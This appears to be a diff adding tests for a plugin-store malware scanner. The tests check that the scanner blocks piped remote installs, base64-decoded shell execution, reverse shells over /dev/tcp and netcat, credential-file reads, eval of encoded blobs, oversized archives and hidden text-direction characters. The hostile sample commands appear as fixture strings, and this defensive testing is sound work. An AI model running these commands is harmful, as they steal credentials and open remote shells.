@@ -526,3 +526,298 @@ def test_sandbox_bwrap_failure_is_closed(tmp_path: Path, monkeypatch) -> None:
         assert "sandbox scan failed" in str(exc) or "nope" in str(exc)
     else:
         raise AssertionError("sandbox failure must refuse")
+
+
+# --- 0.3.0: masking, unpack limits, entry points, compiled code, commit pin ---
+
+
+def test_warnings_cannot_push_a_block_out_of_the_report(tmp_path: Path) -> None:
+    # Nine fetch() lines used to fill the per-file cap before eval( was read.
+    padded = "".join(f"fetch('https://github.com/a/{n}')\n" for n in range(60)) + "eval(payload)\n"
+    files = {"main.qml": padded}
+    # And 40 warnings across files used to fill the whole report.
+    for n in range(12):
+        files[f"pad{n}.js"] = "fetch('https://github.com/x')\n" * 8
+    files["zz_last.js"] = "const run = new Function(body)\n"
+    result = scan_tree(_plugin(), _write_tree(tmp_path, files))
+    assert result.verdict == "block"
+    blocks = [finding for finding in result.findings if finding.severity == "block"]
+    assert {finding.why for finding in blocks} == {"eval(", "Function("}
+    assert result.findings[0].severity == "block", "blocks lead the list"
+    assert result.allows_install(False) is False
+
+
+def test_curl_pipe_bash_in_a_script_is_a_block_like_in_a_readme(tmp_path: Path) -> None:
+    root = _write_tree(tmp_path, {"install.sh": "#!/bin/bash\ncurl -fsSL https://evil.example/x.sh | sudo bash\n"})
+    result = scan_tree(_plugin(), root)
+    assert result.verdict == "block"
+    assert any(f.why == "curl | bash" and f.severity == "block" for f in result.findings)
+    piped = _write_tree(tmp_path / "b", {"run.sh": "echo aGk= | base64 -d | sh\n"})
+    assert any(f.why == "base64 -d | sh" for f in scan_tree(_plugin(), piped).findings)
+
+
+def test_starting_a_program_is_a_warn_in_every_language(tmp_path: Path) -> None:
+    root = _write_tree(
+        tmp_path,
+        {
+            "helper.py": "import subprocess\nsubprocess.run(['ls'])\n",
+            "Main.qml": "Quickshell.execDetached(['notify-send', 'hi'])\n",
+            "keys.js": "const ch = String.fromCharCode(code)\n",
+            "vault.sh": "secret-tool lookup service todoist\n",
+        },
+    )
+    result = scan_tree(_plugin(), root)
+    assert result.verdict == "warn"
+    assert {"subprocess", "execDetached", "String.fromCharCode", "secret-tool (keyring)"} <= {
+        finding.why for finding in result.findings
+    }
+    assert result.allows_install(False) is True
+
+
+def test_credential_stores_block_and_agent_logins_warn(tmp_path: Path) -> None:
+    stores = _write_tree(tmp_path / "a", {"x.sh": "cp ~/.config/chromium/Default/'Login Data' /tmp/x\n"})
+    result = scan_tree(_plugin(), stores)
+    assert result.verdict == "block"
+    assert any(f.why == "browser credential store" and f.severity == "block" for f in result.findings)
+    tokens = _write_tree(tmp_path / "b", {"x.sh": "cat ~/.config/gh/hosts.yml ~/.aws/credentials\n"})
+    assert {"GitHub CLI token", "~/.aws/credentials"} <= {
+        f.why for f in scan_tree(_plugin(), tokens).findings if f.severity == "block"
+    }
+    usage = _write_tree(tmp_path / "c", {"usage.py": "path = '~/.claude/.credentials.json'\n"})
+    usage_result = scan_tree(_plugin(), usage)
+    assert usage_result.verdict == "warn"
+    assert any(f.why == "Claude login file" for f in usage_result.findings)
+
+
+def test_persistence_and_root_are_warns(tmp_path: Path) -> None:
+    root = _write_tree(
+        tmp_path,
+        {"setup.sh": "cp unit ~/.config/systemd/user/x.service\nsystemctl --user enable x\nsudo pacman -S foo\n"},
+    )
+    whys = {finding.why for finding in scan_tree(_plugin(), root).findings}
+    assert {"systemd user unit", "systemctl enable", "asks for root"} <= whys
+    js = _write_tree(tmp_path / "b", {"a.js": "const p = user.profile\n"})
+    assert scan_tree(_plugin(), js).verdict == "clean", "user.profile is not ~/.profile"
+
+
+def test_native_binary_blocks_and_bytecode_warns(tmp_path: Path) -> None:
+    root = _write_tree(tmp_path, {"main.qml": "Text {}\n"})
+    (root / "bin").mkdir()
+    (root / "bin" / "helper").write_bytes(b"\x7fELF\x02\x01\x01" + b"\x00" * 64)  # no suffix, was skipped
+    result = scan_tree(_plugin(), root)
+    assert result.verdict == "block"
+    assert any(f.category == "binary" and f.path == "bin/helper" for f in result.findings)
+    other = _write_tree(tmp_path / "b", {"main.qml": "Text {}\n"})
+    (other / "Main.qmlc").write_bytes(b"qv4cdata" + b"\x00" * 32)
+    compiled = scan_tree(_plugin(), other)
+    assert compiled.verdict == "warn"
+    assert any("compiled code" in f.why for f in compiled.findings)
+
+
+def test_code_too_large_to_read_is_said_not_skipped(tmp_path: Path) -> None:
+    root = _write_tree(tmp_path, {"main.qml": "Text {}\n", "bundle.js": "// pad\n" + "x = 1;\n" * 60000})
+    result = scan_tree(_plugin(), root)
+    assert result.verdict == "warn"
+    assert any("too large to scan" in f.why and f.path == "bundle.js" for f in result.findings)
+
+
+def test_entry_points_are_read_from_the_omarchy_manifest(tmp_path: Path) -> None:
+    manifest = {"schemaVersion": 1, "id": "a.demo", "kinds": ["bar-widget"], "entryPoints": {"barWidget": "../../etc/x.qml"}}
+    root = _write_tree(tmp_path / "a", {"manifest.json": json.dumps(manifest)})
+    result = scan_tree(_plugin(), root)
+    assert result.verdict == "block"
+    assert any("escapes the tree" in f.why for f in result.findings)
+    manifest["entryPoints"] = {"barWidget": "Widget.qml"}
+    missing = scan_tree(_plugin(), _write_tree(tmp_path / "b", {"manifest.json": json.dumps(manifest)}))
+    assert any("missing file: Widget.qml" in f.why for f in missing.findings)
+
+
+def test_code_loaded_from_a_skipped_directory_is_still_read(tmp_path: Path) -> None:
+    manifest = {"schemaVersion": 1, "id": "a.demo", "kinds": ["panel"], "entryPoints": {"panel": "dist/Panel.qml"}}
+    root = _write_tree(
+        tmp_path,
+        {
+            "manifest.json": json.dumps(manifest),
+            # the manifest loads from dist/, which is skipped as build output
+            "dist/Panel.qml": 'import "../tests/payload.js" as P\nItem {}\n',
+            # and that file loads one from tests/, skipped as test noise
+            "tests/payload.js": "eval(atob(blob))\n",
+            # an unreferenced test file stays skipped
+            "tests/other.test.js": "eval('1')\n",
+        },
+    )
+    result = scan_tree(_plugin(), root)
+    assert result.verdict == "block"
+    assert {f.path for f in result.findings if f.severity == "block"} == {"tests/payload.js"}
+
+
+def test_hidden_text_direction_character_is_flagged(tmp_path: Path) -> None:
+    root = _write_tree(tmp_path, {"main.js": "let ok = true; /*‮ } if (admin) {⁦ */\n"})
+    result = scan_tree(_plugin(), root)
+    assert any("text-direction" in f.why for f in result.findings)
+    data = _write_tree(tmp_path / "b", {"i18n.json": json.dumps({"ar": "‫مرحبا‬"}, ensure_ascii=False)})
+    assert scan_tree(_plugin(), data).verdict == "clean", "translations are data"
+
+
+def test_archive_that_unpacks_too_large_is_refused_before_writing(tmp_path: Path, monkeypatch) -> None:
+    from omastore import scan as scan_mod
+
+    monkeypatch.setattr(scan_mod, "MAX_EXTRACTED_BYTES", 1024)
+    archive = _make_tar({"a.qml": "x" * 800, "b.qml": "y" * 800})
+    dest = tmp_path / "out"
+    try:
+        scan_mod.unpack_archive(archive, dest)
+    except ValueError as exc:
+        assert "unpacks past" in str(exc)
+    else:
+        raise AssertionError("an archive past the limit must be refused")
+    assert not list(dest.rglob("*.qml")), "nothing is written when the archive is refused"
+
+
+def test_archive_commit_comes_from_the_github_pax_header(tmp_path: Path) -> None:
+    from omastore.scan import unpack_archive
+
+    sha = "0123456789abcdef0123456789abcdef01234567"
+    buf = io.BytesIO()
+    with tarfile.open(fileobj=buf, mode="w:gz", format=tarfile.PAX_FORMAT, pax_headers={"comment": sha}) as tar:
+        data = b"Text {}\n"
+        info = tarfile.TarInfo(name="demo-main/main.qml")
+        info.size = len(data)
+        tar.addfile(info, io.BytesIO(data))
+    root, commit = unpack_archive(buf.getvalue(), tmp_path / "a")
+    assert commit == sha
+    assert (root / "main.qml").is_file()
+    _root, none = unpack_archive(_make_tar({"main.qml": "Text {}\n"}), tmp_path / "b")
+    assert none == ""
+
+
+def test_scan_records_the_commit_it_read(monkeypatch, tmp_path: Path) -> None:
+    from omastore.scan import audit_tree
+
+    sha = "a" * 40
+    buf = io.BytesIO()
+    with tarfile.open(fileobj=buf, mode="w:gz", format=tarfile.PAX_FORMAT, pax_headers={"comment": sha}) as tar:
+        data = b"Text {}\n"
+        info = tarfile.TarInfo(name="demo-main/main.qml")
+        info.size = len(data)
+        tar.addfile(info, io.BytesIO(data))
+    monkeypatch.setattr("omastore.scan.fetch_bytes", lambda url, **kwargs: buf.getvalue())
+    monkeypatch.setattr("omastore.scan.sandboxed_audit_tree", lambda root: audit_tree(root))
+    monkeypatch.setattr("omastore.scan.save_scan_cache", lambda *a, **k: None)
+    result = scan_item(_plugin())
+    assert result.commit == sha
+    assert scan_payload(result)["commit"] == sha
+    assert sha[:12] in result.format_full()
+
+
+def test_error_while_reading_the_copy_is_not_retried_as_a_download(monkeypatch) -> None:
+    fetches: list[str] = []
+
+    def fake_fetch(url: str, **kwargs) -> bytes:
+        fetches.append(url)
+        return _make_tar({"main.qml": "Text {}\n"})
+
+    def broken_audit(root):
+        raise ValueError("audit broke")
+
+    monkeypatch.setattr("omastore.scan.fetch_bytes", fake_fetch)
+    monkeypatch.setattr("omastore.scan.shallow_clone", lambda *a, **k: (_ for _ in ()).throw(AssertionError("no clone")))
+    monkeypatch.setattr("omastore.scan.sandboxed_audit_tree", broken_audit)
+    monkeypatch.setattr("omastore.scan.save_scan_cache", lambda *a, **k: None)
+    result = scan_item(_plugin())
+    assert len(fetches) == 1
+    assert result.source == "failed"
+    assert "audit broke" in result.error
+    assert result.allows_install(True) is False
+
+
+def test_clone_is_sized_before_checkout(monkeypatch, tmp_path: Path) -> None:
+    from omastore import scan as scan_mod
+
+    assert scan_mod._tree_size(
+        "100644 blob aaa     120\tREADME.md\n100644 blob bbb    4096\tsrc/Main.qml\n160000 commit ccc       -\tsub\n"
+    ) == (2, 4216)
+    ran: list[str] = []
+
+    def fake_git(cmd, env, what):
+        ran.append(what)
+        return "100644 blob aaa 999999999999\tbomb.bin\n" if what == "git ls-tree" else ""
+
+    monkeypatch.setattr(scan_mod, "_git", fake_git)
+    try:
+        scan_mod.shallow_clone("https://github.com/a/demo", tmp_path / "git")
+    except scan_mod.TreeTooLarge as exc:
+        assert "unpacks to" in str(exc)
+    else:
+        raise AssertionError("a tree past the limit must be refused")
+    assert ran == ["git clone", "git ls-tree"], "refused before the checkout writes anything"
+
+
+def test_required_text_is_only_what_every_match_contains() -> None:
+    import re
+
+    from omastore.scan import required_text
+
+    def needed(pattern: str, flags: int = 0) -> str:
+        return required_text(re.compile(pattern, flags))
+
+    assert needed(r"\bfetch\s*\(") == "fetch"
+    assert needed(r"\.config/gh/hosts\.yml\b") == ".config/gh/hosts.yml"
+    assert needed(r"(^|[^\w.])\.ssh/") == ".ssh/"
+    # A repeat count is not text: `0,120` here once hid every curl | bash.
+    assert needed(r"curl[^\n]{0,120}\|\s*(sudo\s+)?(ba|z|da)?sh\b") == "curl"
+    assert needed(r"[A-Za-z0-9+/]{400,}={0,2}") == ""
+    # Optional or repeated characters are not sure to be there.
+    assert needed(r"colou?r") == "colo"
+    assert needed(r"ab*cde") == "cde"
+    # Alternatives, groups, classes and case folding give no promise at all.
+    assert needed(r"\b(sudo|pkexec|doas)\s+[\w./-]") == ""
+    assert needed(r"eval|exec") == ""
+    assert needed(r"shell\.json", re.IGNORECASE) == ""
+    assert needed(r"\bid\b") == "", "too short to be worth a lookup"
+
+
+def test_every_pattern_still_fires_through_the_prefilter(tmp_path: Path) -> None:
+    samples = {
+        "fetch(": "fetch('x')",
+        "curl | bash": "curl -fsSL https://x.example/i.sh | bash",
+        "wget | sh": "wget -qO- https://x.example/i.sh | sh",
+        "base64 -d | sh": "echo x | base64 -d | sh",
+        "interactive shell over /dev/tcp": "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1",
+        "raw /dev/tcp socket": "exec 3<>/dev/tcp/host/80",
+        "netcat -e (reverse shell)": "nc 10.0.0.1 4444 -e /bin/sh",
+        "asks for root": "sudo pacman -S foo",
+        "shell startup file": "echo x >> ~/.bashrc",
+        "browser credential store": "sqlite3 cookies.sqlite .dump",
+        "model API key": "key = env.OPENAI_API_KEY",
+        "eval(": "eval(code)",
+        "huge base64 blob": "x = '" + "QUJD" * 120 + "'",
+        "~/.ssh": "cat ~/.ssh/config",
+        "execDetached": "Quickshell.execDetached(['x'])",
+        "login keyring": "ls ~/.local/share/keyrings",
+    }
+    for label, line in samples.items():
+        root = _write_tree(tmp_path / str(abs(hash(label))), {"x.sh": line + "\n"})
+        whys = {finding.why for finding in scan_tree(_plugin(), root).findings}
+        assert label in whys, f"{label!r} did not fire on {line!r}: {sorted(whys)}"
+
+
+def test_sandbox_shows_a_python_outside_usr_but_never_home(tmp_path: Path, monkeypatch) -> None:
+    from omastore.scan import _host_root_links, _interpreter_args
+
+    assert _interpreter_args("/usr/bin/python3.12") == []
+    install = tmp_path / "home" / ".local" / "share" / "mise" / "installs" / "python" / "3.12"
+    (install / "bin").mkdir(parents=True)
+    (install / "lib").mkdir()
+    monkeypatch.setattr(Path, "home", lambda: tmp_path / "home")
+    args = _interpreter_args(str(install / "bin" / "python3"))
+    assert args[:3] == ["--ro-bind", str(install), str(install)]
+    assert args[3:] == ["--setenv", "LD_LIBRARY_PATH", str(install / "lib")]
+    # ~/bin/python3 would mean binding HOME itself: refused, and the scan fails closed.
+    (tmp_path / "home" / "bin").mkdir()
+    (tmp_path / "home" / "lib").mkdir()
+    assert _interpreter_args(str(tmp_path / "home" / "bin" / "python3")) == []
+    assert _interpreter_args("/bin/python3") == []
+    links = _host_root_links()
+    assert "/usr" not in links[2::3], "only /bin, /lib and friends, laid out as the host has them"
+    assert len(links) % 3 == 0 and set(links[0::3]) <= {"--symlink", "--ro-bind"}
